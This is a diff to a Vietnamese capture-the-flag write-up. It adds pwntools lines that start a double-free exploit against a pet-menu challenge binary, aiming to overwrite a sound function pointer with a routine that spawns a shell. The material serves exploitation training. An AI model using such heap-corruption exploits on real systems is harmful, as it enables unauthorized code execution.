@@ -78,6 +78,14 @@ Hàm `human_sound()` gọi system('/bin/sh').
 
 Ý tưởng là dùng `Double free` để tạo ra 2 con trỏ cùng chứa 1 địa chỉ chunk. Dùng con trỏ feedback ghi đè `human_sound` lên `pet_list->sound`. Sau đó, con trỏ `pet_list[1]` gọi hàm `play_sound`.
 
+- Double free:
+
+
+      p.sendlineafter(b'>',b'1')
+      p.sendlineafter(b'Index:',b'0')
+      p.sendlineafter(b'>',b'2')
+      p.sendlineafter(b'Name:',b'nyan')
+      p.sendlineafter(b'Age:',b'1')
 
 
 
